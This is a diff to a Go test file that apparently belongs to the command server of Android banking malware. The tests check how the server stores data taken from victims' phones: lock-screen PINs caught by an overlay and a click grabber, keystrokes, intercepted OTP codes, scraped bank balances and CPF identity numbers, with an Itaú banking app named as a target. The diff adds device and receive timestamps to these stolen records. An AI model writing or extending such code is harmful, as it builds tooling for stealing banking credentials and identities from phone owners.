@@ -1,34 +1,105 @@
 package main
 
-import "testing"
+import (
+	"testing"
+	"time"
+)
 
 func TestDuplicatePin(t *testing.T) {
-	base := "2026-12-01T12:00:00Z"
-	rec := func(at string) []PinRecord {
-		return []PinRecord{{At: at, Pin: "123456", Pkg: "com.android.systemui"}}
+	rec := func(at, rxAt string) []PinRecord {
+		return []PinRecord{{At: at, RxAt: rxAt, Pin: "123456", Pkg: "com.android.systemui"}}
 	}
 
-	if duplicatePin(nil, base, "123456", "com.android.systemui") {
+	if duplicatePin(nil, "2026-12-01T12:00:00Z", "123456", "com.android.systemui") {
 		t.Fatal("empty history must not be a duplicate")
 	}
 	// The overlay and the click grabber can flush the same code milliseconds apart.
-	if !duplicatePin(rec("2026-12-01T12:00:01Z"), "2026-12-01T12:00:03Z", "123456", "com.android.systemui") {
+	if !duplicatePin(rec("2026-12-01T12:00:01Z", "2026-12-01T12:00:01Z"), "2026-12-01T12:00:03Z", "123456", "com.android.systemui") {
 		t.Fatal("same code within the window must be deduplicated")
 	}
-	// Device clocks may run ahead/behind the server; compare the two stamps, not now().
-	if !duplicatePin(rec("2026-12-01T12:00:05Z"), "2026-12-01T12:00:01Z", "123456", "com.android.systemui") {
-		t.Fatal("device clock offset must still deduplicate")
+	// A wrong device clock must not hide a duplicate: the receive time decides.
+	if !duplicatePin(rec("2026-12-01T11:59:00Z", "2026-12-01T12:00:03Z"), "2026-12-01T12:00:04Z", "123456", "com.android.systemui") {
+		t.Fatal("device clock offset must not defeat dedupe")
 	}
-	if duplicatePin(rec("2026-12-01T11:59:40Z"), "2026-12-01T12:00:00Z", "123456", "com.android.systemui") {
+	// Records written before rx_at existed fall back to at.
+	if !duplicatePin(rec("2026-12-01T12:00:03Z", ""), "2026-12-01T12:00:04Z", "123456", "com.android.systemui") {
+		t.Fatal("legacy record must still deduplicate")
+	}
+	if duplicatePin(rec("2026-12-01T11:59:40Z", "2026-12-01T11:59:40Z"), "2026-12-01T12:00:00Z", "123456", "com.android.systemui") {
 		t.Fatal("same code outside the window must be kept")
 	}
-	if duplicatePin(rec(base), base, "654321", "com.android.systemui") {
+	if duplicatePin(rec("2026-12-01T12:00:00Z", "2026-12-01T12:00:00Z"), "2026-12-01T12:00:00Z", "654321", "com.android.systemui") {
 		t.Fatal("different code must be kept")
 	}
-	if duplicatePin(rec(base), base, "123456", "com.itau") {
+	if duplicatePin(rec("2026-12-01T12:00:00Z", "2026-12-01T12:00:00Z"), "2026-12-01T12:00:00Z", "123456", "com.itau") {
 		t.Fatal("different package must be kept")
 	}
-	if duplicatePin([]PinRecord{{At: "not-a-time", Pin: "123456", Pkg: "com.android.systemui"}}, base, "123456", "com.android.systemui") {
+	if duplicatePin([]PinRecord{{At: "not-a-time", Pin: "123456", Pkg: "com.android.systemui"}}, "2026-12-01T12:00:00Z", "123456", "com.android.systemui") {
 		t.Fatal("unparsable stamps must fall back to keeping the record")
+	}
+}
+
+// The pin handler stores both stamps: at is when the device flushed the code,
+// rx_at is when the server received it.
+func TestPinKeepsDeviceAndReceiveTimes(t *testing.T) {
+	h := minimalHub("uid-1")
+	callDeviceEvent(h, map[string]any{
+		"event": "pin_grabbed", "pin": "1234", "pkg": "com.android.systemui",
+		"ts": float64(1700000000000),
+	})
+	pins := h.devices["uid-1"].Pins
+	if len(pins) != 1 {
+		t.Fatalf("pins = %d", len(pins))
+	}
+	if pins[0].At != "2023-11-14T22:13:20Z" {
+		t.Fatalf("at = %q", pins[0].At)
+	}
+	if pins[0].RxAt == "" || pins[0].RxAt == pins[0].At {
+		t.Fatalf("rx_at = %q", pins[0].RxAt)
+	}
+}
+
+func TestCapturesKeepDeviceAndReceiveTimes(t *testing.T) {
+	h := minimalHub("uid-1")
+	h.leadArchive = NewLeadArchive()
+	ts := float64(1700000000000)
+	callDeviceEvent(h, map[string]any{
+		"event": "keylog", "pkg": "com.x", "field": "pin", "text": "1", "ts": ts,
+	})
+	callDeviceEvent(h, map[string]any{
+		"event": "otp_grabbed", "pkg": "com.x", "code": "1234", "field": "code", "ts": ts,
+	})
+	callDeviceEvent(h, map[string]any{
+		"event": "bank_scraped", "pkg": "com.x", "ts": ts,
+		"accounts": []any{map[string]any{"name": "conta", "balance": "10"}},
+	})
+	callDeviceEvent(h, map[string]any{
+		"event": "lead_grab", "pkg": "com.x", "ts": ts,
+		"fields": map[string]any{"cpf": "123"},
+	})
+
+	d := h.devices["uid-1"]
+	if len(d.Keylog) != 1 || len(d.Otps) != 1 || len(d.BankScrapes) != 1 {
+		t.Fatalf("keylog=%d otps=%d banks=%d", len(d.Keylog), len(d.Otps), len(d.BankScrapes))
+	}
+	var leads []LeadRecord
+	for i := 0; i < 50; i++ {
+		if leads = h.leadArchive.Load("uid-1"); len(leads) == 1 {
+			break
+		}
+		time.Sleep(10 * time.Millisecond)
+	}
+	if len(leads) != 1 {
+		t.Fatalf("leads = %d", len(leads))
+	}
+	for _, rec := range []struct{ at, rx string }{
+		{d.Keylog[0].At, d.Keylog[0].RxAt},
+		{d.Otps[0].At, d.Otps[0].RxAt},
+		{d.BankScrapes[0].At, d.BankScrapes[0].RxAt},
+		{leads[0].At, leads[0].RxAt},
+	} {
+		if rec.at != "2023-11-14T22:13:20Z" || rec.rx == "" || rec.rx == rec.at {
+			t.Fatalf("at=%q rx=%q", rec.at, rec.rx)
+		}
 	}
 }
